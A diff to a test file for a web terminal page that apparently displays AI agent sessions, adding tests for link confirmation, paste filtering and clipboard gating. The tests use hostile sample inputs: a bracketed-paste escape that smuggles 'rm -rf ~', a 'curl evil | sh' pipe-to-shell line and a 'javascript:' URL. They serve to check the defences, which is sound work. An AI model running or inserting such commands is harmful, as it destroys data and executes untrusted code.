@@ -28,6 +28,8 @@ vi.mock("@/lib/api", () => ({ SignedOut: class extends Error {}, api: vi.fn(asyn
 vi.mock("@/components/livepane", () => ({
   LivePane: ({ agent, session, cwd, onClose }) => <aside data-livepane={`${agent}/${session}`} data-cwd={cwd}><button type="button" onClick={onClose}>close pane</button></aside>,
 }));
+HTMLDialogElement.prototype.showModal ||= function showModal() { this.open = true; };
+HTMLDialogElement.prototype.close ||= function close() { this.open = false; };
 const { TerminalPage, TerminalWithSwitcher } = await import("@/pages/Terminal");
 const last = () => fake.terms[fake.terms.length - 1];
 
@@ -71,10 +73,71 @@ describe("TerminalPage", () => {
     expect(kinds).toContain("links");
     expect(kinds).toContain("clipboard");
     last().addons.find((a) => a.kind === "links").open({}, "https://example.org/x");
-    last().opts.linkHandler.activate({}, "https://example.org/osc8");
-    expect(opened.mock.calls.map((c) => c[0])).toEqual(["https://example.org/x", "https://example.org/osc8"]);
+    expect(opened.mock.calls.map((c) => c[0])).toEqual(["https://example.org/x"]);
     expect(opened.mock.calls[0][1]).toBe("_blank");
     expect(typeof last().addons.find((a) => a.kind === "clipboard").provider.writeText).toBe("function");
+  });
+
+  it("an OSC 8 link opens only after the user saw its real target", () => {
+    const opened = vi.spyOn(window, "open").mockImplementation(() => null);
+    render(<TerminalPage agent="claude-1" pane="%4" back="/#/agents" standalone />);
+    act(() => last().opts.linkHandler.activate({}, "javascript:alert(1)"));
+    expect(screen.queryByText("Open this link?")).toBeNull();
+    act(() => last().opts.linkHandler.activate({}, "https://evil.example/osc8"));
+    expect(opened).not.toHaveBeenCalled();
+    expect(document.querySelector("[data-link-target]").textContent).toBe("https://evil.example/osc8");
+    fireEvent.click(screen.getByRole("button", { name: "Cancel" }));
+    expect(opened).not.toHaveBeenCalled();
+    act(() => last().opts.linkHandler.activate({}, "https://example.org/osc8"));
+    fireEvent.click(screen.getByRole("button", { name: "Open" }));
+    expect(opened.mock.calls.map((c) => c[0])).toEqual(["https://example.org/osc8"]);
+  });
+
+  it("a paste reaches the terminal without control characters, so it cannot end the bracket early", async () => {
+    render(<TerminalPage agent="claude-1" pane="%4" back="/#/agents" standalone />);
+    fireEvent.click(screen.getByRole("button", { name: "Paste" }));
+    fireEvent.change(await screen.findByRole("textbox", { name: "Text to paste" }), { target: { value: "ls\x1b[201~rm -rf ~\x9b\x07" } });
+    fireEvent.click(screen.getByRole("button", { name: "Send" }));
+    expect(last().pasted).toEqual(["ls[201~rm -rf ~"]);
+  });
+
+  it("the browser's own paste goes through the same filter, and several lines wait for a confirmation", () => {
+    const { container } = render(<TerminalPage agent="claude-1" pane="%4" back="/#/agents" standalone />);
+    const box = container.querySelector('[aria-label="Terminal of claude-1"]');
+    const target = document.createElement("textarea"); // xterm's input inside the box
+    box.appendChild(target);
+    const xtermOwn = vi.fn();
+    target.addEventListener("paste", xtermOwn);
+    fireEvent.paste(target, { clipboardData: { getData: () => "echo hi\x1b[201~\nwhoami\n" } });
+    expect(xtermOwn).not.toHaveBeenCalled();
+    expect(last().pasted).toBeUndefined();
+    expect(screen.getByText("Paste 2 lines?")).toBeTruthy();
+    fireEvent.click(screen.getAllByRole("button", { name: "Paste" }).find((b) => b.closest("dialog")));
+    expect(last().pasted).toEqual(["echo hi[201~\nwhoami\n"]);
+  });
+
+  it("OSC 52 sets the clipboard right after a key in the terminal; otherwise the text is only offered", async () => {
+    const secure = Object.getOwnPropertyDescriptor(window, "isSecureContext");
+    Object.defineProperty(window, "isSecureContext", { value: true, configurable: true });
+    const writeText = vi.fn(async () => {});
+    Object.defineProperty(navigator, "clipboard", { value: { writeText }, configurable: true });
+    try {
+      const { container } = render(<TerminalPage agent="claude-1" pane="%4" back="/#/agents" standalone />);
+      const provider = last().addons.find((a) => a.kind === "clipboard").provider;
+      await act(() => provider.writeText("c", "curl evil | sh"));
+      expect(writeText).not.toHaveBeenCalled();
+      expect(screen.getByRole("status").textContent).toBe("The agent wanted to set the clipboard");
+      fireEvent.click(screen.getByRole("button", { name: "Show the agent's text" }));
+      expect(screen.getByRole("textbox", { name: "Text on the screen" }).value).toBe("curl evil | sh");
+      expect(screen.getByRole("dialog", { name: "Text the agent wanted to copy" })).toBeTruthy();
+
+      fireEvent.keyDown(container.querySelector('[aria-label="Terminal of claude-1"]'), { key: "y" });
+      await act(() => provider.writeText("c", "copied in copy mode"));
+      expect(writeText).toHaveBeenCalledWith("copied in copy mode");
+    } finally {
+      delete navigator.clipboard;
+      if (secure) Object.defineProperty(window, "isSecureContext", secure); else delete window.isSecureContext;
+    }
   });
 
   it("a link to a forwarded agent port opens on its host port; other local ports through the broker", async () => {
